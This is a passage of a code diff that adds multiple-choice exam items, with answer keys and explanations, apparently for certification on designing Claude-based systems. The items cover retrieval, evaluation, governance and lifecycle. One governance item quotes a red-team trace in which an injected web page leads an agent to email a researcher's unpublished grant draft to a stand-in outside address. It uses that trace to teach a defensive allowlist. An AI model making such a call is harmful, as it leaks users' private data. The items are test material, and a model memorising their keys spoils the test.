+  "e": "B matches each method to the corpus shape, which is general retrieval practice. Code splits at functions or classes so a signature stays with its body, and the file path tells the model where it lives. Short records go one per chunk, so a search for one valve returns that valve rather than an 800-token blend of seven. Template-built standards have guaranteed structure, so numbered sections (with tables kept whole) are safe boundaries. The reports have no reliable structure and already reach 0.94, so fixed size with overlap, the dependable fallback, stays. Measure recall@20 again after the change. A applies one method everywhere: similarity between sentences says little about where a function ends, and it can merge or split short records arbitrarily. C keeps the cause of the low scores: 800-token windows still pack several records into one chunk and cut functions, and more overlap only adds tokens. D puts whole files into chunks that can be far larger than a function, still merges asset records, and replaces a fallback that works (0.94) with page breaks that fall mid-sentence."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A bus franchise's planning assistant answers analysts from an index of 1.2 million trip records, each embedded as a short chunk such as 'Route 14, 07:42, Market Street, 11 min late, not cancelled'. Analysts ask questions like 'How many route 14 departures ran more than 5 minutes late in March, by week?'. On 40 such questions checked against the operations database, 37 of the assistant's totals were wrong, although every trip it cited was real. The same records sit in that database, which the assistant may be given access to, and answers may take up to 30 seconds. What should the architect change?",
+  "o": [
+   "Pass 200 chunks to the model instead of 20 and add reranking, so that more of the matching trips reach the model before it counts them",
+   "Add contextual BM25 beside the embeddings, so that route numbers and dates match exactly and the right trips rank at the top of results",
+   "Prepend each route's monthly punctuality summary to every chunk, so that the model can read the totals from whichever chunks return",
+   "Give the assistant a read-only query tool on the operations database, so that the database filters and counts the trips it reports"
+  ],
+  "c": 3,
+  "e": "D routes a filter-and-aggregate question to the system that can answer it exactly. Similarity search returns the top few chunks most like the question; it never sees every matching trip and cannot sum or group, which is why the totals were wrong even though each cited trip was real. A query tool lets the database apply the route, date and lateness filters and count by week, well within 30 seconds, and a read-only credential keeps it to least privilege (lesson 3.1). A still hands the model a sample: route 14 has thousands of March departures, so 200 chunks cannot hold them all, and the model would be counting by eye. B improves which records rank first, but ranking is not counting; the answer is still built from the top 20. C adds a general summary to each chunk, which Anthropic found gives very limited retrieval gains; it also fixes one slice (monthly, per route) and cannot answer by week or by any other filter."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A museum's digital team uses Claude Code with a project MCP server for its collections API. A developer put the server's API key in the project's .mcp.json, which is committed to the repository, and a secret scanner flagged it after volunteers had made 14 forks. The key can read and write all 310,000 catalogue records, and the six developers need write access for their cataloguing scripts. The team must have the server working again by this afternoon and must make sure the next key cannot leak the same way. Which action meets both needs?",
+  "o": [
+   "Revoke the key and commit a replacement, then rewrite the history to remove the old key and ask the volunteers to delete their forks",
+   "Delete the key from the file in a new commit and ignore .mcp.json in git, keeping the same key so the developers can carry on working",
+   "Revoke the key, and have each developer's run fetch a scoped, short-lived key from a secrets manager, so no key is written to the repository",
+   "Keep the key but limit the collections API to read-only calls from the office network, so that a copied key is useless elsewhere"
+  ],
+  "c": 2,
+  "e": "C does both jobs. Revoking the key stops anyone with a fork from using it, and fetching a scoped, short-lived key from a secrets manager at run time changes where keys live, so nothing sensitive is committed again. Anthropic advises keeping keys out of source control; rotation alone is not enough. A rotates but puts the new key in the same committed file, where it leaks the same way, and history rewriting cannot reach the 14 forks. B leaves the leaked key valid: it is still in the history and in every fork, and ignoring the file now does not unpublish the old commits. D blocks the leaked key outside the office but leaves it valid inside, and read-only access breaks the developers' cataloguing scripts, which need write access."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A veterinary group wants its staff assistant, used in both claude.ai and Claude Code, to follow its 14-step controlled-drugs stocktake procedure, with a register template and a worked example: about 9,000 tokens in all. The procedure needs no live data: staff paste their counts, and the assistant checks them against the steps and fills in the template. About 1 request in 40 concerns the stocktake. The platform team wants the least to build and run, and does not want the procedure's tokens in the other 39 requests. Which mechanism fits?",
+  "o": [
+   "Package the procedure, template and example as a skill, so that only its name and description load until a stocktake request needs it",
+   "Build a remote MCP server with a get_stocktake_procedure tool that returns the text, and connect it to both surfaces with OAuth",
+   "Put the procedure, template and example in the system prompt on both surfaces and cache them, so each request reads them cheaply",
+   "Index the procedure in a RAG pipeline, and have the assistant retrieve the relevant chunks when a request mentions controlled drugs"
+  ],
+  "c": 0,
+  "e": "A fits procedural knowledge that needs no live calls. A skill loads in stages: its name and description are always present, the instructions arrive when a request matches, and bundled files such as the template load only when read. So the 39 other requests carry a short description, not 9,000 tokens, and there is nothing to host. B builds and secures a server, with OAuth, only to return static text; an MCP server earns its cost when the assistant needs live data or actions in another system. C puts all 9,000 tokens in every request: caching lowers their price, not the space they take or the distraction they cause. D cuts a 14-step procedure into chunks, so a search can return step 9 without steps 1 to 8, and it adds an index to build and refresh for one document that must be followed whole."
+ },
+ {
+  "d": "Domain 3 · Integration",
+  "s": "A ferry operator's booking assistant calls the Claude API through the official Python SDK with its default settings. The team's own wrapper also retries each failed call up to 5 times with a fixed 2-second pause. During 25 minutes of 529 overloaded_error responses, the request log shows 15 API requests for every booking conversation that failed, and the error rate climbed as traffic grew. No tool changes anything until the customer confirms, so there are no side effects to repeat. The team wants fewer wasted requests during an overload without losing retries for brief errors. What should it change?",
+  "o": [
+   "Raise the SDK's max_retries to 6 and keep the wrapper, so that every call has more chances to succeed before the conversation fails",
+   "Remove the wrapper and keep the SDK's own retries, which back off exponentially and honour retry-after, so each call makes three tries",
+   "Keep both layers but lengthen the wrapper's pause from 2 to 10 seconds, so that its retries arrive after the overload has had time to clear",
+   "Send every request to a fallback model at the first 529, so that the overloaded primary model is never retried while it is under strain"
+  ],
+  "c": 1,
+  "e": "B keeps one layer of retries. The 15 requests per failure are 5 wrapper tries times 3 SDK attempts (the first request plus two retries by default, as of December 2026, check docs.claude.com), and that multiplied traffic adds to the overload. Removing the wrapper leaves three tries per call with exponential backoff and retry-after handling, so brief errors still recover. A multiplies the layers further: 5 times 7 attempts is 35 requests per failure, which deepens the overload. C still sends 15 requests per failure, just later, and a fixed pause with no random part makes every client retry at the same moments. D gives up the retries for brief errors that the team wants to keep; fallback routing belongs after retries fail on a persistent 529, and moving all traffic at once can hit ramp limits on the fallback model."
+ },
+ {
   "d": "Domain 4 · Evaluation",
   "s": "A group of veterinary practices uses a Claude agent to move vaccination appointments. The agent calls a reschedule_visit tool and then writes a confirmation to the pet owner. Before release, a judge scored every confirmation for accuracy and tone, and the suite also measured p95 time to first token, cost per conversation and 40 injection cases; all passed. In the first month, 23 owners arrived for appointments that did not exist. Logs show reschedule_visit returned an error in each case while the confirmation said the move was done. Which metric would have caught this before release?",
   "o": [
@@ -552,6 +816,90 @@ const Q = [
   ],
   "c": 2,
   "e": "C is right: this is a legitimate deferral. Regressions remain that prompt changes do not fix, the owner does not accept them, and the current model is active, so there is no retirement date forcing a move. Stay pinned and write down the next test date. A judges by the total, which hides 14 unaccepted regressions, and re-baselines on results nobody accepted. B bakes the regressions into the baseline so monitoring never shows them again. D does the opposite of pinning: an alias can move to a different model with no release and no suite run, which is how unmanaged behavioural drift reaches production."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A county archive's agent takes readers' requests to fetch boxes from its off-site store by calling a create_request tool on the store's retrieval system. The supplier's release notes say that from 17 March the response field request_id becomes ref and failures move from the HTTP status into a status field; a staging instance of the new version opens on 3 March. The suite has 120 parser unit tests built on recorded responses from today's system, 400 judged replies and a 12-case smoke eval on each pull request, all passing. The archive's rule is that no reader is told a box is on its way unless the request exists. Which test should the team add before 17 March?",
+  "o": [
+   "An end-to-end test that runs the agent against the staging instance and checks by code that each request exists there",
+   "More parser unit tests, on response bodies the team writes by hand from the release notes, covering the new field and errors",
+   "A rubric line telling the judge to fail any reply that does not quote a request reference in the format the notes describe",
+   "The 12-case smoke eval on each pull request, pointed at the live retrieval system so that every run sees real responses"
+  ],
+  "c": 0,
+  "e": "A is right: the risk sits at the seam between the agent and the supplier's new version, and the archive's rule is about whether a request exists. Only a test that crosses that seam against the real new version, which the staging instance offers from 3 March, and checks the store's records by code would fail if the agent misreads the new format. B fails because hand-written bodies encode the team's reading of the release notes; the unit tests would confirm that assumption, not the supplier's actual output. C still grades the reply, and a reply can quote a reference for a request that was never created, which is the failure the rule forbids. D uses real responses, but the live system keeps the old format until 17 March, so the smoke eval cannot see the change before cutover, and a dozen cases shows that the build answers, not that requests land."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A building society's underwriters receive a Claude-drafted affordability summary for each mortgage application and accept, edit or reject it. Over an eight-week pilot they accepted 2,162 of 2,300 drafts (94%) unchanged, and the steering group wants to approve rollout on that figure. Two senior underwriters then audited 60 accepted drafts blind, working from the source documents: 7 had a wrong income figure, and 5 of those 7 were self-employed applicants, whose income the lending policy averages over two years, a rule the prompt never mentions. The rollout decision must rest on evidence that the summaries are correct. Which measure should it rest on?",
+  "o": [
+   "The acceptance rate, with the rollout target raised to 98% so that fewer than 1 in 50 drafts need an underwriter's edit",
+   "Accuracy against answers worked out blind from the source documents, on a larger sample, reported by income type",
+   "Underwriter satisfaction from an end-of-pilot survey, with rollout approved if the average reaches 4 on a 1 to 5 scale",
+   "Agreement between an LLM judge and the underwriters' accept decisions across all 2,300 drafts, with a target of 95%"
+  ],
+  "c": 1,
+  "e": "B is right: the audit shows acceptance and correctness parting company. Accuracy against answers that experts work out blind from the source documents measures what the decision needs, and reporting it by income type exposes the self-employed cluster. That cluster is a scope gap: the two-year averaging rule was never in the prompt or the cases, so it goes into the specification and the case set before the summaries are scored again. A keeps the same signal with a higher bar; 7 of 60 accepted drafts were wrong, so acceptance counts drafts people took, not drafts that were right. C is a lagging proxy for how the drafts felt, and the same satisfied underwriters accepted the wrong figures. D calibrates a judge to the accept decisions themselves, so it would learn to repeat the very approvals the audit found unreliable."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A seed merchant's order-query assistant is scored on a golden set of 400 labelled cases, version 6, before every prompt change. A new prompt adds 12 few-shot examples and lifts the score from 88% to 97%, against a release floor of 95%. Reviewing the change, a tester finds that 9 of the 12 examples are word-for-word copies of golden-set cases; all 9 now pass, and 7 of them failed under the old prompt. Release is due on Friday, and no new labelled cases can be written before then. What should the team do before deciding?",
+  "o": [
+   "Release the new prompt, since few-shot examples are known to help and the score now clears the 95% floor with room",
+   "Run every golden-set case five times under each prompt, so the 9-point gain is measured with a tighter interval",
+   "Replace the golden set with 400 conversations sampled from this week's traffic and score both prompts on those",
+   "Drop the copied cases from the set, record it as version 7, and score both prompts again on the cases that remain"
+  ],
+  "c": 3,
+  "e": "D is right: a case that also sits in the prompt as a few-shot example is no longer held out, so passing it shows recall, not skill. Removing the overlap from one side, logging the change as a new version so later scores compare like with like, and rescoring both prompts on the same remaining cases gives a fair comparison by Friday without writing any new labels. A trusts a score inflated by the 9 copied cases, 7 of which began passing only once their answers sat in the prompt. B tightens the interval around a contaminated measurement: more trials reduce run-to-run noise, not the leak. C breaks the rule that expected answers are known in advance; this week's conversations have no labels, and none can be written before the release."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A university library is deciding whether to move its research-help assistant from its current model to a candidate model. An LLM judge running on the candidate's model ID compares 400 pairs of answers, each pair graded in both orders, and prefers the candidate in 284 (71%). A blind panel of three librarians grades 80 of the same pairs and prefers the candidate in 38 (48%). Of the 26 pairs where judge and panel disagree, 24 are pairs the judge gave to the candidate. The median answer runs to 148 words for the current model and 152 for the candidate. What should the team change before it trusts the comparison?",
+  "o": [
+   "Grade the 400 pairs again with a judge model that wrote neither set of answers, then recheck agreement with the panel",
+   "Add another 400 pairs graded by the same judge, so that the 71% preference is measured with a narrower interval",
+   "Add a rubric line telling the judge that length earns no credit and that every required fact must be checked against the source",
+   "Have the panel of librarians grade all 800 answers by hand, and base the decision on their preferences alone"
+  ],
+  "c": 0,
+  "e": "A is right: the disagreements cluster on one feature, answers written by the same model as the judge, and the judge favours them. That is self-preference, and the correction is a judge that produced none of the graded answers, checked again against the blind panel before its scores are used. B adds more pairs from the same biased judge, so the interval narrows around the wrong figure. C is the correction for verbosity, but the answer lengths are almost identical, so length cannot explain the pattern, and position was already handled by grading both orders. D replaces the judge with hand-grading of everything, which is slow and costly and corrects nothing; people belong on the sample that calibrates the judge."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A water company's customer agent can call raise_work_order, which dispatches a field engineer at a cost of £180 a visit and cannot be cancelled once the crew sets off. A candidate prompt beats the current one offline by 6 points on 600 paired cases, with a 95% interval of 3 to 9 points. The operations director will accept no unnecessary dispatch to a real customer until the candidate has been seen working on real traffic. A numbered rollback is ready. What should the team do next?",
+  "o": [
+   "Roll the candidate out to all customers with the numbered rollback ready, and watch the dispatch rate for the first week",
+   "Run the candidate in shadow on live traffic, logging the work orders it would raise, and compare them with those sent",
+   "Start a 50/50 A/B test on live traffic for two weeks, measuring the rate of unnecessary dispatches in each arm",
+   "Run the 600 offline cases again with five trials each, so that the 95% interval narrows before any live exposure"
+  ],
+  "c": 1,
+  "e": "B is right: the director's condition is that the candidate is seen on real inputs before any real customer can be affected, and a shadow run does exactly that, answering live traffic with its tool calls recorded instead of executed. Comparing the work orders it would have raised with those actually sent shows whether it does harm. A treats a rollback as the safeguard, but a dispatched crew cannot be recalled, so every bad order before the rollback costs £180 and a customer's day. C exposes half of real customers at once, which comes after a shadow run and a canary, not before them. D sharpens an offline result that is already clear, since the interval excludes zero, and no number of offline trials shows how the candidate behaves on live traffic."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "A logistics firm's pipeline asks Claude to extract each delivery note into JSON that code then parses. On 10 February the team cut max_tokens from 4,096 to 1,024 to save money, and the same afternoon added two fields to the extraction prompt. From 11 February parse failures rose from 0.2% to 6.8%. In the traces of 50 failures, every response stops part-way through an object with stop_reason max_tokens; failing responses run to about 1,020 output tokens, while passing ones average 610. The model ID has not changed. What should the team do?",
+  "o": [
+   "Turn on structured outputs with a JSON schema for the extraction, so every response is shaped to the fields code expects",
+   "Move the pipeline to a stronger model, since the extraction now has two more fields and the longer notes are failing",
+   "Revert the prompt change and the token limit together, then confirm next day that the parse failure rate falls back",
+   "Raise max_tokens above the longest expected extraction, and re-run the 50 failing notes to confirm they now parse"
+  ],
+  "c": 3,
+  "e": "D is right: the traces settle it. Every failure ended with stop_reason max_tokens at about the new 1,024 limit, so the output was cut off rather than badly formed, and the two new fields pushed long notes past the limit. Restoring enough room and re-running the saved failing inputs is the cheapest decisive test, and those notes then belong in the suite as regression cases. A treats truncation as a format problem, but a schema cannot complete a response that stopped at the token limit. B is a model-mismatch fix for a fault that has nothing to do with the model, which has not changed. C reverts both changes at once, throws away the two new fields and teaches nothing about which change caused the failures."
+ },
+ {
+  "d": "Domain 4 · Evaluation",
+  "s": "An energy regulator has Claude summarise every call to its consumer helpline overnight, about 40,000 transcripts a week, for analysts who read the summaries two days later. A month of usage data shows uncached input from the transcripts is 88% of the job's cost and output 9%; each transcript is unique and shares only a 300-token instruction with the others. Finance wants the cost cut this quarter, and the quality lead rules that summary quality must not change, because there is no time to re-run the evaluation before the quarter ends. Which change should the team make?",
+  "o": [
+   "Cache the transcripts with prompt caching, so the 88% of cost spent on input is read back from the cache at a lower rate",
+   "Trim each transcript to the 2,000 tokens around the complaint before summarising, cutting the uncached input share",
+   "Send the nightly job through batch processing, which halves the price and returns its results within a day",
+   "Move the summaries to the smallest current model, whose price per token is far below that of the model in use"
+  ],
+  "c": 2,
+  "e": "C is right: nobody waits for these summaries, which are read two days later, so the batch discount (50% off, with results within 24 hours, as of December 2026, check docs.claude.com) applies and leaves the output unchanged, which meets the quality lead's rule without a re-run. A misreads where caching helps: each transcript is unique, so nothing is read back, and the only shared text, a 300-token instruction, is below the minimum cacheable length (512 tokens or more as of December 2026). B cuts the dominant cost but changes what the model sees, so quality could move and the evaluation would need re-running, which the stem rules out. D trades cost for capability, a lever to use only after the evaluation shows the smaller model clears the floor, and there is no time for that this quarter."
  },
  {
   "d": "Domain 5 · Governance and risk",
@@ -614,6 +962,78 @@ const Q = [
   "e": "B. The evaluation could not have shown this gap: the test set left out paper applications and its labels copied past hiring decisions, which mark old bias as correct. That is evaluation-design bias, and the ladder says fix the evaluation first, because until then nobody knows the size of the real gap or its source. A applies a fix for prompt framing, a source no evidence has shown yet; paired tests come after a sound measurement. C offers an aggregate, which the larger online group dominates, so a tighter interval only measures that group more precisely. D removes a field, but other fields that differ by channel act as proxies and still carry the difference, and the gap stays unmeasured."
  },
  {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A veterinary group's discharge-letter assistant runs on the Claude API. Its compliance team has approved a Skill, discharge-letters, that sets each letter's sections, plain-English wording and drug-name checks, and the tool send_discharge_letter emails the owner and updates the patient record. The clinical board now rules that only a vet may send a letter that changes a dose, and the auditor wants a record of who sent each letter. The product manager's ticket reads: 'Add both rules to discharge-letters; it is already approved, so no code release.' Nurses send about 300 routine letters a day and must keep sending them without waiting. What should the architect do?",
+  "o": [
+   "Add both rules to the approved Skill as the ticket asks, and have Claude end every letter with the sender's name and role",
+   "Send every letter to a vet's approval queue before send_discharge_letter runs, and leave the Skill holding the content rules",
+   "Enforce both rules in send_discharge_letter's code, which takes the sender's role from the login and writes the audit entry",
+   "Add both rules to the Skill, and have a small model check each outgoing letter for a dose change sent by a non-vet"
+  ],
+  "c": 2,
+  "e": "C. Who may send a dose change and the record of who sent each letter must hold whatever Claude decides, so they belong in the application: the tool reads the role from the session and refuses a dose change from a non-vet, and the same code writes the audit entry at the call. The Skill keeps what it is good at, the letter's content. A puts both rules in text Claude follows by choice: a wrong choice, an injected line or a later edit removes them, and a signature line Claude writes is not an audit record. B closes the path but makes all 300 routine nurse letters wait for a vet, which breaks the stated use. D still leaves the rules as requests, and the screening model sees the letter, not the login, so it cannot know who sent it; no audit record exists either."
+ },
+ {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A university library's research assistant, built on the Agent SDK, fetches web pages for researchers and has a send_summary tool that emails a summary to any address. The stated use: researchers send summaries to colleagues at any address ending @northfield.ac.uk at once, with no approval step. Pages are already screened by a small model before Claude reads them. In a red-team run the trace shows fetch_page(url=<a conference site>) followed by send_summary(to='drop@paste-bin.example', body=<the researcher's unpublished grant draft>); the screen had marked that page clean. Which change closes this exfiltration path?",
+  "o": [
+   "Have send_summary's code refuse any recipient outside northfield.ac.uk before it sends, returning an error to Claude",
+   "Retrain the screening prompt on this page's hidden text so the small model rejects pages carrying similar instructions",
+   "Add a system prompt rule that summaries go only to colleagues, never to addresses that appear in fetched page text",
+   "Require a librarian to approve every send_summary call after seeing the recipient and the body of the summary"
+  ],
+  "c": 0,
+  "e": "A. The harm happens at one call, send_summary to an outside address, so the control goes there: an allowlist checked in the tool's code before it runs refuses the injected recipient whatever the model was persuaded to do, and colleagues at northfield.ac.uk still get summaries at once. Keep this payload in the adversarial regression set. B improves a screen that has already missed this page; it lowers the odds, but the next payload it misses still reaches send_summary. C is a prompt rule, a request the same injected text can argue around, while the tool stays able to send anywhere. D closes the path but adds an approval step to every send, which the stated use rules out."
+ },
+ {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A council's waste-collection assistant answers residents and books bulky-item collections through a contractor's server. The draft risk register gives every failure row the same detection signal: an alert on the failed-request rate, which counts client timeouts, API errors and errors returned by the contractor's server. One week of pilot logs shows: (1) 14 requests timed out at 60 seconds; (2) 6 requests returned 529 overloaded; (3) 23 replies, each returned with HTTP 200, quoted a collection fee £15 below the published fee schedule; (4) 9 bookings failed with a 400 after the contractor renamed a parameter. Which addition gives a detection signal to a failure that has none today?",
+  "o": [
+   "For (1), a 95th-percentile latency alert, so slow requests are seen before they reach the 60-second timeout",
+   "For (2), retries with backoff and a separate 529 alert, so platform overload is told apart from other errors",
+   "For (4), an hourly contract test against the contractor's tool list, so a renamed parameter shows up earlier",
+   "For (3), a code check of every quoted fee against the fee schedule, with an alert on the rate of mismatches"
+  ],
+  "c": 3,
+  "e": "D. Row 3 is a model-intrinsic failure: each wrong fee came back on a successful request, so the failed-request alert never moves and the row has no detection at all. Only a check that reads the content, here every quoted fee against the schedule in code, shows it (and the same check can stop the reply). A, B and C are sound practices aimed at infrastructure or dependency faults that the stated alert already counts. A: the timeouts are counted as failed requests. B: 529s are counted too, and retries are a control, not a detection signal. C would catch the renamed parameter sooner, but the failed bookings already return a 400 the alert counts, so that row is detected today."
+ },
+ {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A train operator's assistant drafts 2,400 delay-compensation replies a day, and three staff can review 450 between them before replies go out next morning. Each day about 160 replies award more than £100, code finds about 40 whose award differs from the timetable record, and about 20 customers ask for a person to check. Last month every error that cost more than £100 was in one of those three groups. Claude also gives each reply a confidence score, which nobody has yet compared with which replies were wrong. The operations lead proposes reviewing a random 19% of all replies. What should the architect recommend?",
+  "o": [
+   "Keep the random 19% of all 2,400 replies, so that every kind of reply has the same chance of being checked by staff",
+   "Read all 220 triggered replies in full, and use the other 230 review slots on a random draw from routine replies",
+   "Read all 220 triggered replies in full, and stop checking routine replies, since last month's costly errors were not there",
+   "Read every reply with a confidence score below 0.8, which the pilot shows comes to about 450 replies on a normal day"
+  ],
+  "c": 1,
+  "e": "B. Stratify by risk: every reply an objective trigger selects (high value, a failed check in code, a request for a person) is read, and the remaining capacity measures the routine stratum with a random sample of about one in ten, reported as its own error rate. A treats a £300 award like a £4 one: a 19% sample leaves about four in five high-value replies unread. C reads the risky replies but stops measuring the routine 2,180, so a fall in their quality after a prompt or model change would go unseen; one month without costly errors there proves little. D routes by a score the model gives itself that has never been tested against outcomes, so it may skip high-value errors while filling capacity with harmless replies."
+ },
+ {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A Dutch online optician serves customers across the EU. Its order-help assistant calls the Claude API directly, and the company accepted Anthropic's Commercial Terms when it opened the account. Before launch, the data protection officer lists every party that will receive customer personal data: Anthropic (chat text with names and order details; Commercial Terms); a vector database host (embeddings of order notes; signed processing agreement); an analytics service reached through an MCP connector (full chat transcripts; the service's click-through free-tier terms only); a courier API (name and address for delivery changes; signed processing agreement). The DPO's rule is that personal data goes only to processors bound by Article 28 terms. What does the architect do before launch?",
+  "o": [
+   "Ask Anthropic for a separately signed data processing agreement, since terms accepted online at sign-up are not enough",
+   "Turn on zero data retention for the Claude API organisation, so no processor keeps chat transcripts after each reply",
+   "Stop sending transcripts to the analytics service until processing terms meeting Article 28 are signed with it",
+   "Pseudonymise customer names before chat text reaches Claude, keeping the re-identification key in the optician's systems"
+  ],
+  "c": 2,
+  "e": "C. The only recipient without Article 28 processing terms is the analytics service, and it receives the most data: full transcripts. Data must not flow to it until terms are signed (or it receives nothing personal). A misreads the Anthropic position: as of December 2026, Anthropic's Data Processing Addendum is incorporated into its Commercial Terms, so accepting those terms accepted it, with the customer as controller and Anthropic as processor (check the current terms). B acts on how long Anthropic keeps data, a period, and does nothing about a third party that has no processing terms at all. D is good minimisation for the Claude hop, but the failing hop is the analytics service, which still receives full transcripts under click-through terms."
+ },
+ {
+  "d": "Domain 5 · Governance and risk",
+  "s": "A housing association's repairs assistant reads tenants' repair reports and sets each one's priority. Tenants who write short, informal messages say their repairs wait longer. The architect runs a paired test: 200 real reports, each rewritten once in formal, detailed English with the same facts. Claude marks 21% of the originals urgent and 38% of the rewrites. The system prompt says 'Treat a report as urgent when the tenant describes the fault precisely and completely', and its four example reports are all long and formal. Most hazard details (a gas smell, water near electrics) appear only in the free text of a report. What should the architect change first?",
+  "o": [
+   "Rewrite the urgency criterion around the hazard reported, add informal example reports, then rerun the paired test",
+   "Rebalance the launch test set so that informal reports appear in the same share as in live traffic, then measure again",
+   "Remove the free text, and have Claude set priority only from the fault category the tenant picked on the online form",
+   "Add a note to every reply that priority was set with AI help, with a link that lets the tenant ask staff to review it"
+  ],
+  "c": 0,
+  "e": "A. The paired test changed only the writing style and the result changed, so the system is reacting to style itself: the source is prompt framing. The criterion rewards precise, complete writing and every example is formal, so fix the criterion and the examples, then rerun the paired test to confirm the gap closes. B fixes evaluation design, a different source; better test coverage would measure the gap but leave the prompt that causes it. C removes the style signal by removing the free text, which is where most hazard details are, so urgent repairs would be missed. D gives transparency and a challenge route, both worth having, but the tenants writing informally would still be ranked lower."
+ },
+ {
   "d": "Domain 6 · Stakeholders and lifecycle",
   "s": "A ferry operator is about to sign the draft SLA for its Claude booking assistant, which runs on Anthropic's standard tier. Clause 1 says 95% of complete replies arrive within 10 seconds of the passenger's message, judged each calendar month; at the busiest hour the team measured 6 seconds. Clause 2 promises 99.95% availability per month and defines an available minute as one in which the assistant returns a reply written by Claude. Clause 3 commits to 98% correct fares on a held-out set of 800 real questions, with staff correcting any reported error within one working day; the measured rate is 99.1%. Which change should the architect make before signing?",
   "o": [
@@ -636,6 +1056,42 @@ const Q = [
   ],
   "c": 0,
   "e": "A is right. The package is missing an assumption: a condition the design relies on and does not check. The specification closes it with all four parts: the document (the assumptions list), the content (the condition, who keeps it true and how to check it), the owner in the receiving team and the place (beside the code). B adds more of a document the team already has; a longer limitations list does not tell anyone the index needs rebuilding, who does it or how to check. C keeps the build team on call: the digital team still cannot act alone, and the gap is still there when the agreement ends. D waits for the gap to show in production: complaints arrive late, residents may never notice a stale status, and a quiet system can still be giving wrong answers."
+ },
+ {
+  "d": "Domain 6 · Stakeholders and lifecycle",
+  "s": "A county archive's sponsor wants Claude to draft catalogue descriptions for 40,000 uncatalogued letters. The discovery notes say: 'must be quick and good'; archivists now describe 30 letters a day each, with a 7% error rate measured on a 200-letter audit; descriptions must follow the archive's cataloguing standard; nothing from closed files may leave the UK region. The sponsor will decide go or no-go at a review fixed for the end of an eight-week pilot, and the engineering lead starts building the pilot's evaluation set on Monday. What should the architect do first?",
+  "o": [
+   "Build the evaluation set from 300 audited letters now, and set the go/no-go pass mark once the first pilot scores are in",
+   "Write user stories for each step of the archivists' workflow, so the build team knows every function the pilot provides",
+   "Plan a survey of the archivists at the end of the pilot, and go ahead if most say the drafts save them real time",
+   "Agree with the sponsor now an error rate that means go and one that means stop, both set against the 7% baseline"
+  ],
+  "c": 3,
+  "e": "D. 'Quick and good' is a direction, not a requirement, and the go/no-go review needs figures agreed in advance: a success threshold and a stop threshold, set against the measured 7% baseline (and, the same way, a figure for 'quick'). Agreed now, they also tell the engineering lead what the evaluation set must measure. A lets the first results choose the target, so the review can only confirm whatever happened. B adds functional detail, but the missing piece is the measurable quality and speed the decision depends on. C measures how archivists feel, with no threshold and no comparison to the baseline, so it cannot show the drafts meet the cataloguing standard."
+ },
+ {
+  "d": "Domain 6 · Stakeholders and lifecycle",
+  "s": "A regional bus operator must decide whether its Claude assistant may issue refunds of up to £30 without staff approval. The decision goes to one 30-minute committee: the finance director, the head of legal, the head of IT security and the engineering lead. On 1,000 test requests, 12 refunds were wrong (1.2%, 95% interval about 0.5% to 1.9%), which puts the residual risk at about £400 a month of wrong refunds; the finance director is the person who must accept it. The architect holds a 14-page technical design. How should the briefing be built?",
+  "o": [
+   "Present the 14-page design in full to the whole committee, so that every member hears the same evidence in the same words",
+   "Open with the decision asked, your recommendation and the residual risk, then a section per reader citing one table",
+   "Send each member a separate summary holding only the figures for their own area, so nobody reads what they do not need",
+   "Give the finance director a one-page note on cost and savings, and send the other three the technical design to read"
+  ],
+  "c": 1,
+  "e": "B. Lead with the decision, the recommendation and the headline risk, so the finance director can see in the first lines what she is asked to accept (about £400 a month, from a 1.2% error rate with its interval); then give legal, security and engineering their own sections, all pointing back to the same figures. A buries the decision in 14 pages: in 30 minutes the finance director cannot find what she is accepting, nor legal the duties and controls. C splits the facts, so one reader can accept a risk another never sees, and the residual risk may reach no one in full. D omits the residual risk from the one reader who must accept it, and hands the others a design rather than the controls and duties they need."
+ },
+ {
+  "d": "Domain 6 · Stakeholders and lifecycle",
+  "s": "A garden-centre chain's customer assistant has been live for four months. The team ships a fortnightly iteration, and a change goes live once the 900-case regression suite passes. Four items wait for the next iteration: (1) shorten replies, whose median is 210 words; (2) add the new plant-care leaflets to the retrieval index; (3) let the assistant cancel and refund online orders itself, where today it drafts a cancellation that staff carry out; (4) move to the successor model, since Anthropic has announced the current model's retirement in 60 days. Which item must leave the iteration and go back through design before anyone builds it?",
+  "o": [
+   "Item 1, because changing reply length alters what every customer receives and so needs a new decision record first",
+   "Item 4, because a model change can shift every answer and so needs a new design cycle rather than a suite rerun",
+   "Item 3, because the assistant takes on an action with outside effect that its current tool contract never allowed",
+   "Item 2, because new documents in the index change what the assistant can say and so need a fresh risk register"
+  ],
+  "c": 2,
+  "e": "C. Item 3 changes a component's responsibility and an interface contract: the assistant moves from drafting to carrying out refunds, an action with outside effect that cannot simply be undone. That reopens design: a decision record, a new tool contract, a risk register row and a gate where needed, with evaluations extended before build. A is a prompt edit inside the same contracts; the regression suite is the right check. B is a dated dependency change behind unchanged interfaces: rerun the full baseline well before the retirement date, which is iteration with a deadline, not redesign. D adds documents of the same kind; it needs new evaluation cases, not a new design cycle."
  },
  {
   "d": "Domain 7 · Developer enablement",
@@ -672,10 +1128,34 @@ const Q = [
   ],
   "c": 1,
   "e": "B is right. If the policy allows Claude to approve, GitHub may accept Claude's approving review as the single approval the branch rule asks for, so the rule is met with no person involved. An unconditional rule covering every path makes Claude comment instead of approve, so the required approval has to come from a person. Listing Code Review in that rule as advisory restores its automatic reviews (they normally stop once a policy file exists unless a rule names Code Review) without letting its result decide anything. A is more automated review: by itself Code Review neither approves nor blocks, and a clean review does not prove the code correct. C records where Claude helped; it approves and blocks nothing and names no owner. D is guidance that Claude reads and nothing enforces, and the policy file would still let Claude's approval satisfy the branch rule."
+ },
+ {
+  "d": "Domain 7 · Developer enablement",
